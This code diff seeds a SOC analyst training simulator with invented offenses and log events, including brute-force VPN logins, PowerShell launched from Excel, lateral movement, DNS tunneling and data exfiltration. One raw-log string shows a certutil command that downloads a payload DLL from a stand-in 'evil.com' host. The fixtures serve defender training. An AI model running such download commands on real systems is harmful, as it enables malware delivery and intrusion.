@@ -173,6 +173,139 @@ const createInitialLogSources = (): LogSource[] => {
   ];
 };
 
+// Seed offenses so the Offense Queue is never empty
+const createInitialOffenses = (now: Date): SOCOffense[] => [
+  {
+    id: 'OFF-2024-0047',
+    timestamp: new Date(now.getTime() - 12 * 60000),
+    name: 'Brute Force from Tor Exit Node → Successful VPN Login',
+    description: '47 failed VPN logins followed by successful auth for user r.kumar from known Tor exit node 185.220.101.34. Post-login RDP to DC01 detected.',
+    severity: 'critical',
+    category: 'Credential Attack → Lateral Movement',
+    sourceEvents: ['EVT-VPN-4821', 'EVT-VPN-4822', 'EVT-WIN-9012'],
+    affectedAssets: ['VPN-GW-01', 'DC01', 'WORKSTATION-089'],
+    affectedUsers: ['r.kumar'],
+    status: 'new',
+    correlationRule: 'CR-001',
+    mitreMapping: 'T1110.001 → T1021.002',
+    slaDeadline: new Date(now.getTime() + 15 * 60000),
+    notes: []
+  },
+  {
+    id: 'OFF-2024-0046',
+    timestamp: new Date(now.getTime() - 38 * 60000),
+    name: 'PowerShell Encoded Command Execution on WORKSTATION-015',
+    description: 'EXCEL.EXE spawned powershell.exe with -EncodedCommand flag. Subsequent DNS query to newly registered domain c2-update-service.xyz.',
+    severity: 'critical',
+    category: 'Malware Execution → C2 Communication',
+    sourceEvents: ['EVT-EDR-3301', 'EVT-DNS-7788'],
+    affectedAssets: ['WORKSTATION-015'],
+    affectedUsers: ['a.verma'],
+    status: 'investigating',
+    assignee: 'SOC Analyst (You)',
+    correlationRule: 'CR-002',
+    mitreMapping: 'T1059.001 → T1071.004',
+    slaDeadline: new Date(now.getTime() + 5 * 60000),
+    notes: ['Shift handover flagged this — needs priority investigation']
+  },
+  {
+    id: 'OFF-2024-0045',
+    timestamp: new Date(now.getTime() - 95 * 60000),
+    name: 'Lateral Movement via SMB to Multiple File Servers',
+    description: 'PsExec connections from WORKSTATION-023 to FILE-SRV-01, FILE-SRV-02, and DB01 within 8 minutes. Source user has standard privileges.',
+    severity: 'high',
+    category: 'Lateral Movement',
+    sourceEvents: ['EVT-FW-1120', 'EVT-FW-1121', 'EVT-FW-1122'],
+    affectedAssets: ['WORKSTATION-023', 'FILE-SRV-01', 'FILE-SRV-02', 'DB01'],
+    affectedUsers: ['m.patel'],
+    status: 'new',
+    correlationRule: 'CR-003',
+    mitreMapping: 'T1021.002',
+    slaDeadline: new Date(now.getTime() + 25 * 60000),
+    notes: []
+  },
+  {
+    id: 'OFF-2024-0044',
+    timestamp: new Date(now.getTime() - 140 * 60000),
+    name: 'Large Outbound Data Transfer to External IP',
+    description: '2.3 GB transferred over SMB/HTTPS from FILE-SRV-01 to external IP 45.33.32.156. Destination IP has low reputation score.',
+    severity: 'high',
+    category: 'Data Exfiltration',
+    sourceEvents: ['EVT-FW-1200', 'EVT-PRX-0890'],
+    affectedAssets: ['FILE-SRV-01'],
+    affectedUsers: ['unknown'],
+    status: 'new',
+    correlationRule: 'CR-004',
+    mitreMapping: 'T1041',
+    slaDeadline: new Date(now.getTime() + 10 * 60000),
+    notes: []
+  },
+  {
+    id: 'OFF-2024-0043',
+    timestamp: new Date(now.getTime() - 200 * 60000),
+    name: 'After-Hours VPN Access to HR Confidential Share',
+    description: 'Terminated employee p.sharma logged in via VPN at 22:45 IST and accessed Aadhaar records on HR-SRV. DLP alert triggered on 15MB upload to Google Drive.',
+    severity: 'high',
+    category: 'Insider Threat → Data Breach',
+    sourceEvents: ['EVT-VPN-5500', 'EVT-WIN-9200', 'EVT-DLP-0012'],
+    affectedAssets: ['HR-SRV', 'VPN-GW-01'],
+    affectedUsers: ['p.sharma'],
+    status: 'new',
+    correlationRule: 'CR-006',
+    mitreMapping: 'T1213 → T1567',
+    slaDeadline: new Date(now.getTime() + 8 * 60000),
+    notes: []
+  },
+  {
+    id: 'OFF-2024-0042',
+    timestamp: new Date(now.getTime() - 280 * 60000),
+    name: 'DNS Tunneling Activity from WORKSTATION-089',
+    description: '250+ unique DNS TXT queries with Base64-encoded subdomains to data-sync-service.xyz in 5 minutes. Behavioral baseline deviation of 400%.',
+    severity: 'medium',
+    category: 'Covert Channel',
+    sourceEvents: ['EVT-DNS-8800', 'EVT-DNS-8801'],
+    affectedAssets: ['WORKSTATION-089'],
+    affectedUsers: ['s.reddy'],
+    status: 'new',
+    mitreMapping: 'T1048.003',
+    slaDeadline: new Date(now.getTime() + 45 * 60000),
+    notes: []
+  },
+  {
+    id: 'OFF-2024-0041',
+    timestamp: new Date(now.getTime() - 350 * 60000),
+    name: 'Multiple Failed MFA Attempts — Service Account',
+    description: 'Service account svc-backup-01 failed MFA 12 times from internal IP. Account normally authenticates via certificate, not MFA.',
+    severity: 'medium',
+    category: 'Identity Anomaly',
+    sourceEvents: ['EVT-IAM-3300'],
+    affectedAssets: ['IAM-01'],
+    affectedUsers: ['svc-backup-01'],
+    status: 'open',
+    mitreMapping: 'T1078.001',
+    slaDeadline: new Date(now.getTime() + 60 * 60000),
+    notes: ['Could be misconfiguration — verify with IT Ops']
+  }
+];
+
+// Seed events so the Event Stream is never empty
+const createInitialEvents = (now: Date): SOCObservableEvent[] => [
+  { id: 'EVT-VPN-4821', timestamp: new Date(now.getTime() - 14 * 60000), source: 'vpn', tool: 'siem', eventType: 'VPN Login Failure (47x)', description: '47 failed VPN login attempts from 185.220.101.34 (Tor exit node) targeting user r.kumar', severity: 'high', rawLog: 'Feb 14 08:15:23 VPN-GW-01 vpnd[4821]: AUTH FAIL user=r.kumar src=185.220.101.34 attempts=47', parsedFields: { user: 'r.kumar', src_ip: '185.220.101.34', attempts: 47 }, iocIndicators: ['Tor exit node', 'brute force pattern'] },
+  { id: 'EVT-VPN-4822', timestamp: new Date(now.getTime() - 13 * 60000), source: 'vpn', tool: 'siem', eventType: 'VPN Login Success (Anomalous)', description: 'Successful VPN login for r.kumar from Tor exit node after 47 failures', severity: 'critical', rawLog: 'Feb 14 08:22:41 VPN-GW-01 vpnd[4822]: AUTH SUCCESS user=r.kumar src=185.220.101.34', parsedFields: { user: 'r.kumar', src_ip: '185.220.101.34', event_id: '4624' }, iocIndicators: ['Tor exit node', 'post-bruteforce success'] },
+  { id: 'EVT-WIN-9012', timestamp: new Date(now.getTime() - 12 * 60000), source: 'windows_event', tool: 'siem', eventType: 'RDP to Domain Controller', description: 'RDP connection from VPN session IP to DC01 — r.kumar has no admin privileges', severity: 'critical', rawLog: 'EventID=4624 LogonType=10 TargetUser=r.kumar SourceIP=10.0.5.88 Workstation=DC01', parsedFields: { event_id: '4624', logon_type: 10, target: 'DC01' }, iocIndicators: ['lateral movement', 'privilege abuse'] },
+  { id: 'EVT-EDR-3301', timestamp: new Date(now.getTime() - 40 * 60000), source: 'edr_telemetry', tool: 'edr', eventType: 'Suspicious Process Chain', description: 'EXCEL.EXE → powershell.exe -EncodedCommand [Base64] on WORKSTATION-015', severity: 'critical', rawLog: 'PID=3456 PPID=2345 Image=powershell.exe CommandLine=-enc SQBFAFgA...', parsedFields: { parent: 'EXCEL.EXE', child: 'powershell.exe', host: 'WORKSTATION-015' }, iocIndicators: ['LOLBin abuse', 'macro execution'] },
+  { id: 'EVT-DNS-7788', timestamp: new Date(now.getTime() - 39 * 60000), source: 'dns', tool: 'ndr', eventType: 'Suspicious DNS Query', description: 'DNS A query to c2-update-service.xyz from WORKSTATION-015 — domain registered 1 day ago', severity: 'high', rawLog: 'query: c2-update-service.xyz IN A from 10.10.3.15', parsedFields: { query: 'c2-update-service.xyz', type: 'A', src: '10.10.3.15' }, iocIndicators: ['newly registered domain', 'C2 indicator'] },
+  { id: 'EVT-FW-1120', timestamp: new Date(now.getTime() - 98 * 60000), source: 'firewall', tool: 'ndr', eventType: 'SMB Connection to File Server', description: 'PsExec/SMB connection from WORKSTATION-023 to FILE-SRV-01 (port 445)', severity: 'medium', rawLog: 'ALLOW TCP 10.10.3.23:49821 -> 10.10.5.10:445 (SMB)', parsedFields: { src: '10.10.3.23', dst: '10.10.5.10', port: 445 } },
+  { id: 'EVT-FW-1200', timestamp: new Date(now.getTime() - 142 * 60000), source: 'firewall', tool: 'siem', eventType: 'Large Outbound Transfer', description: '2.3 GB outbound from FILE-SRV-01 to external IP 45.33.32.156 over HTTPS', severity: 'high', rawLog: 'ALLOW TCP 10.10.5.10:443 -> 45.33.32.156:443 bytes=2473901568', parsedFields: { src: 'FILE-SRV-01', dst: '45.33.32.156', bytes: 2473901568 }, iocIndicators: ['data exfiltration', 'external transfer'] },
+  { id: 'EVT-DLP-0012', timestamp: new Date(now.getTime() - 198 * 60000), source: 'dlp', tool: 'compliance', eventType: 'PII Data Exfiltration Alert', description: 'DLP detected Aadhaar number patterns in 15MB HTTPS POST to drive.google.com from p.sharma', severity: 'critical', rawLog: 'DLP ALERT: PII_AADHAAR match in HTTPS POST to drive.google.com user=p.sharma size=15MB', parsedFields: { user: 'p.sharma', dest: 'drive.google.com', pattern: 'PII_AADHAAR', size: '15MB' }, iocIndicators: ['PII exfiltration', 'personal cloud upload'] },
+  { id: 'EVT-DNS-8800', timestamp: new Date(now.getTime() - 282 * 60000), source: 'dns', tool: 'ndr', eventType: 'DNS Tunneling Pattern', description: '250+ unique subdomains with Base64 encoding to data-sync-service.xyz in 5 min', severity: 'high', rawLog: 'query: dXNlcm5hbWU9cy5yZWRkeQ==.data-sync-service.xyz IN TXT', parsedFields: { pattern: 'base64_subdomain', count: 250, domain: 'data-sync-service.xyz' }, iocIndicators: ['DNS tunneling', 'covert channel'] },
+  { id: 'EVT-IAM-3300', timestamp: new Date(now.getTime() - 352 * 60000), source: 'iam', tool: 'siem', eventType: 'Service Account MFA Failures', description: 'svc-backup-01 failed MFA 12 times — account uses certificate auth, not MFA', severity: 'medium', rawLog: 'IAM: MFA_FAIL account=svc-backup-01 src=10.10.1.50 attempts=12', parsedFields: { account: 'svc-backup-01', attempts: 12, auth_method: 'MFA' } },
+  { id: 'EVT-PRX-0890', timestamp: new Date(now.getTime() - 5 * 60000), source: 'proxy', tool: 'siem', eventType: 'Blocked URL Category', description: 'User d.singh attempted access to hacking-tools category URL via web proxy — blocked', severity: 'low', rawLog: 'PROXY BLOCK user=d.singh url=hackertools.net category=hacking-tools', parsedFields: { user: 'd.singh', url: 'hackertools.net', action: 'BLOCK' } },
+  { id: 'EVT-WIN-9500', timestamp: new Date(now.getTime() - 3 * 60000), source: 'windows_event', tool: 'siem', eventType: 'Scheduled Task Created', description: 'New scheduled task "WindowsUpdate" created on WORKSTATION-015 pointing to C:\\Temp\\update.dll', severity: 'high', rawLog: 'EventID=4698 TaskName=WindowsUpdate Action=C:\\Temp\\update.dll User=a.verma', parsedFields: { event_id: '4698', task: 'WindowsUpdate', action: 'C:\\Temp\\update.dll' }, iocIndicators: ['persistence mechanism', 'fake update'] },
+  { id: 'EVT-EDR-3400', timestamp: new Date(now.getTime() - 2 * 60000), source: 'edr_telemetry', tool: 'edr', eventType: 'certutil.exe Download', description: 'certutil.exe -urlcache -split -f used to download DLL from external URL on WORKSTATION-015', severity: 'high', rawLog: 'PID=6789 Image=certutil.exe CommandLine=-urlcache -split -f http://evil.com/payload.dll', parsedFields: { process: 'certutil.exe', technique: 'LOLBin download' }, iocIndicators: ['LOLBin', 'payload download'] },
+  { id: 'EVT-FW-1300', timestamp: new Date(now.getTime() - 1 * 60000), source: 'firewall', tool: 'ndr', eventType: 'C2 Beacon Pattern Detected', description: 'Periodic HTTPS connections every 60s from WORKSTATION-015 to 45.33.32.156 — beacon pattern', severity: 'critical', rawLog: 'ALLOW TCP 10.10.3.15:443 -> 45.33.32.156:443 interval=60s count=15', parsedFields: { src: 'WORKSTATION-015', dst: '45.33.32.156', interval: '60s', beacon_count: 15 }, iocIndicators: ['C2 beacon', 'periodic callback'] }
+];
+
 const createInitialState = (): SOCEnvironmentState => {
   const now = new Date();
   const shiftStart = new Date(now);
@@ -199,8 +332,8 @@ const createInitialState = (): SOCEnvironmentState => {
     },
     tools: SOC_TOOLS,
     logSources: createInitialLogSources(),
-    eventStream: [],
-    offenses: [],
+    eventStream: createInitialEvents(now),
+    offenses: createInitialOffenses(now),
     activeModuleId: null,
     labIntegrations: new Map(),
     activeAttackChains: [],
